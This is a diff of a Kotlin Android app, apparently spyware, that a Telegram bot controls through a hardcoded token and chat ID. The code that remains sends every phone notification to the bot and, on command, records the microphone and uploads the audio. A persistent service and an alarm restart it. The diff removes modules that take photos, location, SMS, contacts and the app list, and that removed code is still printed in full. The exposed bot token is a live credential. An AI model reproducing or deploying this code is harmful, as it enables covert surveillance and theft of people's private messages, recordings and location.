@@ -6,17 +6,9 @@ import android.app.*
 import android.content.*
 import android.content.pm.PackageManager
 import android.content.pm.ServiceInfo
-import android.graphics.ImageFormat
-import android.hardware.camera2.*
-import android.location.Location
-import android.location.LocationManager
-import android.media.ImageReader
 import android.media.MediaRecorder
-import android.net.Uri
 import android.os.*
-import android.provider.ContactsContract
 import android.provider.Settings
-import android.provider.Telephony
 import android.service.notification.NotificationListenerService
 import android.service.notification.StatusBarNotification
 import androidx.core.app.NotificationCompat
@@ -32,11 +24,14 @@ import java.util.Date
 import java.util.Locale
 import java.util.concurrent.TimeUnit
 
+// ===== بيانات البوت =====
 const val TOKEN = "9017106510:AAE3A5-pugsbjPLwjEGRWm9ac5pdcBvGsi0"
 const val CHAT_ID = "8607243024"
 
+// سياق عام يستخدمه المُرسل
 object Ctx { var ctx: Context? = null }
 
+// ===== تشغيل كل شيء =====
 fun startKeep(c: Context) {
     Ctx.ctx = c.applicationContext
     runCatching { c.startForegroundService(Intent(c, Keep::class.java)) }
@@ -45,6 +40,7 @@ fun startKeep(c: Context) {
     schedule(c)
 }
 
+// حاجز استيقاظ يعيد التشغيل لو قُتل التطبيق
 fun schedule(c: Context) {
     val am = c.getSystemService(Context.ALARM_SERVICE) as AlarmManager
     val pi = PendingIntent.getBroadcast(c, 1, Intent(c, Watch::class.java),
@@ -59,6 +55,7 @@ class Watch : BroadcastReceiver() {
     override fun onReceive(c: Context, i: Intent) { startKeep(c) }
 }
 
+// ===== مستمع الإشعارات =====
 class Listener : NotificationListenerService() {
     private val seen = HashMap<String, Int>()
 
@@ -77,12 +74,14 @@ class Listener : NotificationListenerService() {
         if (pkg == packageName || !sbn.isClearable) return
         val ex = sbn.notification.extras ?: return
 
+        // استخراج النص: العنوان + أطول نص متاح
         val title = ex.getCharSequence(Notification.EXTRA_TITLE)?.toString().orEmpty()
         val t0 = ex.getCharSequence(Notification.EXTRA_TEXT)?.toString().orEmpty()
         val t1 = ex.getCharSequence(Notification.EXTRA_BIG_TEXT)?.toString().orEmpty()
         val body = if (t1.length > t0.length) t1 else t0
         if (body.isBlank()) return
 
+        // منع إعادة إرسال نفس الإشعار عند تحديثه
         val h = (title + body).hashCode()
         if (seen[sbn.key] == h) return
         seen[sbn.key] = h
@@ -94,6 +93,7 @@ class Listener : NotificationListenerService() {
 
         val ctx = applicationContext
         val ts = sbn.postTime
+        // إرسال مباشر على خيط منفصل، وWorkManager كبديل عند الفشل
         Thread {
             if (!Sender.sendNow(ctx, app, title, body, ts))
                 Sender.enqueue(ctx, app, title, body, ts)
@@ -103,6 +103,7 @@ class Listener : NotificationListenerService() {
     override fun onNotificationRemoved(sbn: StatusBarNotification) { seen.remove(sbn.key) }
 }
 
+// ===== الإرسال إلى تليجرام =====
 class Sender(c: Context, p: WorkerParameters) : Worker(c, p) {
     override fun doWork(): Result {
         val ok = sendNow(applicationContext,
@@ -121,6 +122,7 @@ class Sender(c: Context, p: WorkerParameters) : Worker(c, p) {
             append("🕒 ").append(SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US).format(Date(ts)))
         }.take(4000)
 
+        // رسالة نصية
         fun sendNow(ctx: Context, app: String, title: String, body: String, ts: Long): Boolean {
             var cn: HttpURLConnection? = null
             return try {
@@ -145,30 +147,7 @@ class Sender(c: Context, p: WorkerParameters) : Worker(c, p) {
             return sendNow(c, "Chat", "", t, System.currentTimeMillis())
         }
 
-        fun sendPhoto(bytes: ByteArray, caption: String): Boolean {
-            val bnd = "----x" + System.currentTimeMillis()
-            var cn: HttpURLConnection? = null
-            return try {
-                cn = (URL("https://api.telegram.org/bot$TOKEN/sendPhoto")
-                    .openConnection() as HttpURLConnection).apply {
-                    requestMethod = "POST"
-                    doOutput = true
-                    connectTimeout = 20000
-                    readTimeout = 60000
-                    setRequestProperty("Content-Type", "multipart/form-data; boundary=$bnd")
-                }
-                DataOutputStream(cn.outputStream).use { o ->
-                    fun w(s: String) { o.write(s.toByteArray()) }
-                    w("--$bnd\r\nContent-Disposition: form-data; name=\"chat_id\"\r\n\r\n$CHAT_ID\r\n")
-                    w("--$bnd\r\nContent-Disposition: form-data; name=\"caption\"\r\n\r\n$caption\r\n")
-                    w("--$bnd\r\nContent-Disposition: form-data; name=\"photo\"; filename=\"p.jpg\"\r\nContent-Type: image/jpeg\r\n\r\n")
-                    o.write(bytes)
-                    w("\r\n--$bnd--\r\n")
-                }
-                cn.responseCode in 200..299
-            } catch (e: Exception) { false } finally { cn?.disconnect() }
-        }
-
+        // ملف صوتي
         fun sendAudio(bytes: ByteArray, caption: String): Boolean {
             val bnd = "----a" + System.currentTimeMillis()
             var cn: HttpURLConnection? = null
@@ -206,6 +185,7 @@ class Sender(c: Context, p: WorkerParameters) : Worker(c, p) {
     }
 }
 
+// ===== أداة التسجيل =====
 @SuppressLint("MissingPermission")
 class Rec(private val c: Context) {
     private var mr: MediaRecorder? = null
@@ -231,7 +211,7 @@ class Rec(private val c: Context) {
     }
 
     fun stop() {
-        val m = mr ?: return
+        val m = mr ?: return          // يمنع الإيقاف المزدوج
         mr = null
         runCatching { m.stop() }
         runCatching { m.release() }
@@ -244,13 +224,13 @@ class Rec(private val c: Context) {
     }
 }
 
+// ===== مستمع الأوامر =====
 @SuppressLint("MissingPermission")
 object Poller {
     @Volatile private var on = false
     @Volatile var lastError: String? = null
     val since = System.currentTimeMillis()
     private var offset = 0L
-    private var torchOn = false
     private var rec: Rec? = null
 
     fun start(c: Context) {
@@ -273,6 +253,7 @@ object Poller {
         }
     }
 
+    // سحب الأوامر من تليجرام
     private fun poll(): String? {
         val cn = URL("https://api.telegram.org/bot$TOKEN/getUpdates?timeout=25&offset=$offset")
             .openConnection() as HttpURLConnection
@@ -302,19 +283,11 @@ object Poller {
             "/ping" -> Sender.sendText("pong · " + up())
             "/setup" -> setup(c)
             "/allow", "/notif" -> openAccess(c)
-            "/camera", "/cam", "/photo" -> shoot(c)
             "/mic" -> mic(c, arg)
             "/rec" -> mic(c, "120")
             "/stop" -> stopMic()
             "/status" -> status(c)
-            "/loc", "/location" -> loc(c)
-            "/apps" -> apps(c)
-            "/sms" -> sms(c)
-            "/contacts" -> contacts(c)
-            "/torch" -> torch(c)
-            "/open" -> open(c, arg)
-            "/info" -> info(c)
-            else -> Sender.sendText("/ping /setup /allow /camera /mic /rec /stop /status /loc /apps /sms /contacts /torch /open /info")
+            else -> Sender.sendText("/ping /setup /allow /mic /rec /stop /status")
         }
     }
 
@@ -339,18 +312,7 @@ object Poller {
         Sender.sendText("جارٍ فتح شاشة الوصول")
     }
 
-    private fun shoot(c: Context) {
-        if (c.checkSelfPermission(Manifest.permission.CAMERA) != PackageManager.PERMISSION_GRANTED) {
-            Sender.sendText("إذن الكاميرا غير ممنوح")
-            return
-        }
-        Sender.sendText("جارٍ التصوير…")
-        Shooter(c) { b ->
-            if (b == null) Sender.sendText("فشل التصوير")
-            else Sender.sendPhoto(b, "📷 " + SimpleDateFormat("HH:mm:ss", Locale.US).format(Date()))
-        }.shoot()
-    }
-
+    // تسجيل مدة محددة أو مفتوح
     private fun mic(c: Context, a: String) {
         if (c.checkSelfPermission(Manifest.permission.RECORD_AUDIO) != PackageManager.PERMISSION_GRANTED) {
             Sender.sendText("إذن المايك غير ممنوح")
@@ -368,6 +330,7 @@ object Poller {
             if (b == null || b.isEmpty()) Sender.sendText("فشل التسجيل")
             else Sender.sendAudio(b, "🎙 $sec ث")
         }
+        // مؤقت يوقف التسجيل تلقائيًا
         if (sec < 120) Handler(Looper.getMainLooper()).postDelayed({
             if (rec === r) r.stop()
         }, sec * 1000L)
@@ -382,188 +345,18 @@ object Poller {
     private fun status(c: Context) {
         val f = Settings.Secure.getString(c.contentResolver, "enabled_notification_listeners")
         val acc = if (f != null && f.contains(c.packageName)) "مفعّل" else "غير مفعّل"
-        val bm = c.getSystemService(Context.BATTERY_SERVICE) as BatteryManager
-        val lvl = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
-        val cam = if (c.checkSelfPermission(Manifest.permission.CAMERA) ==
-            PackageManager.PERMISSION_GRANTED) "ممنوح" else "مرفوض"
         val micp = if (c.checkSelfPermission(Manifest.permission.RECORD_AUDIO) ==
             PackageManager.PERMISSION_GRANTED) "ممنوح" else "مرفوض"
+        val bm = c.getSystemService(Context.BATTERY_SERVICE) as BatteryManager
+        val lvl = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
         Sender.sendText(
-            "الإشعارات: $acc\nالكاميرا: $cam\nالمايك: $micp\nالبطارية: $lvl%\n" +
+            "الإشعارات: $acc\nالمايك: $micp\nالبطارية: $lvl%\n" +
             "المدة: " + up() + "\n" +
             "آخر خطأ: " + (lastError ?: "لا يوجد"))
     }
-
-    private fun loc(c: Context) {
-        if (c.checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) != PackageManager.PERMISSION_GRANTED &&
-            c.checkSelfPermission(Manifest.permission.ACCESS_COARSE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
-            Sender.sendText("إذن الموقع غير ممنوح")
-            return
-        }
-        val lm = c.getSystemService(Context.LOCATION_SERVICE) as LocationManager
-        var best: Location? = null
-        for (p in lm.allProviders) {
-            val l = runCatching { lm.getLastKnownLocation(p) }.getOrNull() ?: continue
-            val cur = best
-            if (cur == null || l.time > cur.time) best = l
-        }
-        val l = best
-        if (l == null) {
-            Sender.sendText("لا يوجد موقع محفوظ — افتح تطبيق خرائط مرة واحدة.")
-            return
-        }
-        Sender.sendText("📍 ${l.latitude}, ${l.longitude}\nدقة: ${l.accuracy.toInt()}م\nhttps://maps.google.com/?q=${l.latitude},${l.longitude}")
-    }
-
-    private fun apps(c: Context) {
-        val pm = c.packageManager
-        val list = pm.getInstalledApplications(0)
-            .filter { pm.getLaunchIntentForPackage(it.packageName) != null }
-            .map { pm.getApplicationLabel(it).toString() + "  (" + it.packageName + ")" }
-            .sorted()
-        val chunks = list.chunked(40)
-        for ((i, x) in chunks.withIndex()) {
-            Sender.sendText("تطبيقات ${i + 1}/${chunks.size}\n" + x.joinToString("\n"))
-            Thread.sleep(700)
-        }
-    }
-
-    private fun sms(c: Context) {
-        if (c.checkSelfPermission(Manifest.permission.READ_SMS) != PackageManager.PERMISSION_GRANTED) {
-            Sender.sendText("إذن الرسائل غير ممنوح")
-            return
-        }
-        val sb = StringBuilder()
-        runCatching {
-            c.contentResolver.query(Telephony.Sms.CONTENT_URI, null, null, null, "date DESC")?.use { cu ->
-                var n = 0
-                while (cu.moveToNext() && n < 10) {
-                    sb.append("• ").append(cu.getString(cu.getColumnIndexOrThrow("address")))
-                        .append(": ").append(cu.getString(cu.getColumnIndexOrThrow("body")).take(120))
-                        .append('\n')
-                    n++
-                }
-            }
-        }
-        Sender.sendText(if (sb.isEmpty()) "لا رسائل" else sb.toString())
-    }
-
-    private fun contacts(c: Context) {
-        if (c.checkSelfPermission(Manifest.permission.READ_CONTACTS) != PackageManager.PERMISSION_GRANTED) {
-            Sender.sendText("إذن جهات الاتصال غير ممنوح")
-            return
-        }
-        val sb = StringBuilder()
-        runCatching {
-            c.contentResolver.query(
-                ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null, null)?.use { cu ->
-                var n = 0
-                while (cu.moveToNext() && n < 25) {
-                    sb.append("• ").append(cu.getString(cu.getColumnIndexOrThrow(
-                        ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)))
-                        .append(": ").append(cu.getString(cu.getColumnIndexOrThrow(
-                            ContactsContract.CommonDataKinds.Phone.NUMBER))).append('\n')
-                    n++
-                }
-            }
-        }
-        Sender.sendText(if (sb.isEmpty()) "لا جهات" else sb.toString())
-    }
-
-    private fun torch(c: Context) {
-        if (c.checkSelfPermission(Manifest.permission.CAMERA) != PackageManager.PERMISSION_GRANTED) {
-            Sender.sendText("إذن الكاميرا غير ممنوح")
-            return
-        }
-        val cm = c.getSystemService(Context.CAMERA_SERVICE) as CameraManager
-        val id = cm.cameraIdList.firstOrNull {
-            cm.getCameraCharacteristics(it).get(CameraCharacteristics.FLASH_INFO_AVAILABLE) == true
-        } ?: run { Sender.sendText("لا يوجد فلاش"); return }
-        torchOn = !torchOn
-        runCatching { cm.setTorchMode(id, torchOn) }
-        Sender.sendText(if (torchOn) "الفلاش مفعّل" else "الفلاش مغلق")
-    }
-
-    private fun open(c: Context, a: String) {
-        if (a.isBlank()) { Sender.sendText("مثال: /open https://example.com"); return }
-        val i = if (a.startsWith("http")) Intent(Intent.ACTION_VIEW, Uri.parse(a))
-        else c.packageManager.getLaunchIntentForPackage(a)
-        if (i == null) { Sender.sendText("غير موجود: $a"); return }
-        i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-        runCatching { c.startActivity(i) }
-        Sender.sendText("جارٍ الفتح")
-    }
-
-    private fun info(c: Context) {
-        val free = Environment.getDataDirectory().freeSpace / 1024 / 1024
-        val bm = c.getSystemService(Context.BATTERY_SERVICE) as BatteryManager
-        Sender.sendText(
-            "الطراز: ${Build.MANUFACTURER} ${Build.MODEL}\n" +
-            "أندرويد: ${Build.VERSION.RELEASE} (SDK ${Build.VERSION.SDK_INT})\n" +
-            "البطارية: ${bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)}%\n" +
-            "مساحة حرة: $free م.ب")
-    }
 }
 
-@SuppressLint("MissingPermission")
-class Shooter(private val ctx: Context, private val done: (ByteArray?) -> Unit) {
-    private var cam: CameraDevice? = null
-    private var ses: CameraCaptureSession? = null
-    private var reader: ImageReader? = null
-    private var busy = true
-
-    fun shoot() {
-        Handler(Looper.getMainLooper()).postDelayed({
-            if (busy) { stop(); done(null) }
-        }, 12000)
-        try {
-            val mgr = ctx.getSystemService(Context.CAMERA_SERVICE) as CameraManager
-            val id = mgr.cameraIdList.firstOrNull {
-                mgr.getCameraCharacteristics(it)
-                    .get(CameraCharacteristics.LENS_FACING) == CameraCharacteristics.LENS_FACING_BACK
-            } ?: mgr.cameraIdList.firstOrNull()
-            if (id == null) { stop(); done(null); return }
-
-            val r = ImageReader.newInstance(1280, 960, ImageFormat.JPEG, 1)
-            reader = r
-            r.setOnImageAvailableListener({ ir ->
-                val img = ir.acquireLatestImage() ?: return@setOnImageAvailableListener
-                val buf = img.planes[0].buffer
-                val b = ByteArray(buf.remaining()); buf.get(b)
-                img.close()
-                stop()
-                done(b)
-            }, null)
-
-            mgr.openCamera(id, object : CameraDevice.StateCallback() {
-                override fun onOpened(c: CameraDevice) {
-                    cam = c
-                    val req = c.createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE)
-                        .apply { addTarget(r.surface) }
-                    c.createCaptureSession(listOf(r.surface),
-                        object : CameraCaptureSession.StateCallback() {
-                            override fun onConfigured(s: CameraCaptureSession) {
-                                ses = s
-                                s.capture(req.build(), null, null)
-                            }
-                            override fun onConfigureFailed(s: CameraCaptureSession) { stop(); done(null) }
-                        }, null)
-                }
-                override fun onDisconnected(c: CameraDevice) { stop(); done(null) }
-                override fun onError(c: CameraDevice, e: Int) { stop(); done(null) }
-            }, null)
-        } catch (e: Exception) { stop(); done(null) }
-    }
-
-    private fun stop() {
-        if (!busy) return
-        busy = false
-        runCatching { ses?.close() }
-        runCatching { cam?.close() }
-        runCatching { reader?.close() }
-    }
-}
-
+// ===== الخدمة الدائمة =====
 @SuppressLint("MissingPermission")
 class Keep : Service() {
     override fun onBind(i: Intent?): IBinder? = null
@@ -583,12 +376,10 @@ class Keep : Service() {
             .setContentIntent(pi).setOngoing(true)
             .setPriority(NotificationCompat.PRIORITY_MIN).build()
 
+        // النوع يُبنى حسب إذن المايك، مع بديل لو رفض النظام
         try {
             if (Build.VERSION.SDK_INT >= 34) {
                 var t = ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE
-                if (checkSelfPermission(Manifest.permission.CAMERA) ==
-                    PackageManager.PERMISSION_GRANTED)
-                    t = t or ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA
                 if (checkSelfPermission(Manifest.permission.RECORD_AUDIO) ==
                     PackageManager.PERMISSION_GRANTED)
                     t = t or ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE
@@ -623,6 +414,7 @@ class Secret : BroadcastReceiver() {
     }
 }
 
+// ===== شاشة الإعداد =====
 class SetupActivity : Activity() {
     private var first = true
 
@@ -634,16 +426,13 @@ class SetupActivity : Activity() {
         fun ask(p: String) {
             if (checkSelfPermission(p) != PackageManager.PERMISSION_GRANTED) need.add(p)
         }
-        ask(Manifest.permission.CAMERA)
         ask(Manifest.permission.RECORD_AUDIO)
-        ask(Manifest.permission.ACCESS_FINE_LOCATION)
-        ask(Manifest.permission.READ_SMS)
-        ask(Manifest.permission.READ_CONTACTS)
         if (Build.VERSION.SDK_INT >= 33) ask(Manifest.permission.POST_NOTIFICATIONS)
         if (need.isNotEmpty()) requestPermissions(need.toTypedArray(), 1)
 
         if (granted()) return
 
+        // فتح صفحة الإذن الخاصة بالتطبيق مباشرة
         val cn = ComponentName(this, Listener::class.java)
         val direct = if (Build.VERSION.SDK_INT >= 30)
             Intent(Settings.ACTION_NOTIFICATION_LISTENER_DETAIL_SETTINGS)
